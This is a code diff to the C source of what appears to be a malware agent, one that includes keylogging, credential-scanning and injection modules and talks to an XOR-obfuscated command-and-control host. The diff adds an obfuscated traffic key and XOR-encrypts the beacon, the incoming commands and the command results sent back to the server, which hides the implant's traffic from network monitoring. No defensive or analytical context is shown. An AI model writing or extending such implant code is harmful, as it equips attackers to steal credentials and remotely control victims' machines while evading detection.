@@ -10,6 +10,7 @@
 
 #include "../include/keylog.h"
 #include "../include/credscan.h"
+#include "xor.h"
 #include "modules/config/config.h"
 #include "modules/fivenine/fivenine.h"
 #include "modules/injection/injection.h"
@@ -30,6 +31,9 @@
 #ifndef FS_C2_PORT
 #define FS_C2_PORT 0
 #endif
+#ifndef FS_TRAFFIC_KEY_ENC
+#define FS_TRAFFIC_KEY_ENC ""
+#endif
 
 /** XOR key for the build-time-encoded C2 host (same as the string key). */
 enum { FS_C2_XOR_KEY = 0x5A };
@@ -42,6 +46,7 @@ enum {
     FS_RECONNECT_DELAY_MS = 30000,
     FS_C2_ADDR_MAX = 64,
     FS_AGENT_ID_MAX = 32,
+    FS_TRAFFIC_KEY_MAX = 64,
     FS_COMMAND_MAX = 2048,
     FS_OUTPUT_MAX = 65536,
     FS_RESULT_EXTRA = 128,
@@ -97,6 +102,8 @@ typedef struct fs_agent_ctx_s {
     char c2_addr[FS_C2_ADDR_MAX];
     int c2_port;
     char agent_id[FS_AGENT_ID_MAX];
+    char traffic_key[FS_TRAFFIC_KEY_MAX];
+    size_t traffic_key_len;
 } fs_agent_ctx_s;
 
 typedef struct fs_service_state_s {
@@ -226,6 +233,23 @@ static bool fs_c2_host_decode(char *out, size_t out_len) {
     return true;
 }
 
+/* Decode the XOR-obfuscated traffic key; empty means encryption is off. */
+static bool fs_traffic_key_decode(char *out, size_t out_len) {
+    const size_t len = strlen(FS_TRAFFIC_KEY_ENC);
+    if (len == 0U) {
+        out[0] = '\0';
+        return true;
+    }
+    if (len + 1U > out_len) {
+        return false;
+    }
+    for (size_t i = 0U; i < len; i++) {
+        out[i] = (char)(FS_TRAFFIC_KEY_ENC[i] ^ (char)FS_C2_XOR_KEY);
+    }
+    out[len] = '\0';
+    return true;
+}
+
 static bool fs_agent_load_config(fs_agent_ctx_s *ctx) {
     if (ctx == NULL) {
         return false;
@@ -274,6 +298,11 @@ static bool fs_agent_init(fs_agent_ctx_s *ctx) {
     }
 
     (void)fs_agent_load_config(ctx);
+
+    if (!fs_traffic_key_decode(ctx->traffic_key, sizeof(ctx->traffic_key))) {
+        return false;
+    }
+    ctx->traffic_key_len = strlen(ctx->traffic_key);
     return true;
 }
 
@@ -321,7 +350,8 @@ static bool fs_send_all(SOCKET socket_handle, const char *data, size_t length) {
     return true;
 }
 
-static bool fs_recv_line(SOCKET socket_handle, char *buffer, size_t buffer_len) {
+static bool fs_recv_line(fs_agent_ctx_s *ctx, SOCKET socket_handle, char *buffer,
+                         size_t buffer_len) {
     if (socket_handle == INVALID_SOCKET || buffer == NULL || buffer_len < 2U) {
         return false;
     }
@@ -331,8 +361,23 @@ static bool fs_recv_line(SOCKET socket_handle, char *buffer, size_t buffer_len) 
         return false;
     }
 
+    if (ctx != NULL && ctx->traffic_key_len > 0U) {
+        (void)xor_transform((const uint8_t *)buffer, (uint8_t *)buffer,
+                            (size_t)received, (const uint8_t *)ctx->traffic_key,
+                            ctx->traffic_key_len);
+    }
     buffer[received] = '\0';
     return true;
+}
+
+/* Send one message, XOR-encrypting it with the shared key when configured. */
+static bool fs_send_wire(fs_agent_ctx_s *ctx, SOCKET socket_handle, char *data,
+                         size_t length) {
+    if (ctx->traffic_key_len > 0U && length > 0U) {
+        (void)xor_transform((const uint8_t *)data, (uint8_t *)data, length,
+                            (const uint8_t *)ctx->traffic_key, ctx->traffic_key_len);
+    }
+    return fs_send_all(socket_handle, data, length);
 }
 
 /*
@@ -445,11 +490,11 @@ static bool fs_agent_session(fs_agent_ctx_s *ctx, SOCKET socket_handle) {
         char beacon[FS_AGENT_ID_MAX + FS_BEACON_EXTRA] = {0};
         const int beacon_len = snprintf(beacon, sizeof(beacon), "BEACON %s", ctx->agent_id);
         if (beacon_len < 0 || (size_t)beacon_len >= sizeof(beacon) ||
-            !fs_send_all(socket_handle, beacon, (size_t)beacon_len)) {
+            !fs_send_wire(ctx, socket_handle, beacon, (size_t)beacon_len)) {
             return false;
         }
 
-        if (!fs_recv_line(socket_handle, command, sizeof(command))) {
+        if (!fs_recv_line(ctx, socket_handle, command, sizeof(command))) {
             return false;
         }
 
@@ -470,7 +515,7 @@ static bool fs_agent_session(fs_agent_ctx_s *ctx, SOCKET socket_handle) {
         const int result_len =
             snprintf(result, sizeof(result), "RESULT %s %s", ctx->agent_id, output);
         if (result_len < 0 || (size_t)result_len >= sizeof(result) ||
-            !fs_send_all(socket_handle, result, (size_t)result_len)) {
+            !fs_send_wire(ctx, socket_handle, result, (size_t)result_len)) {
             return false;
         }
 
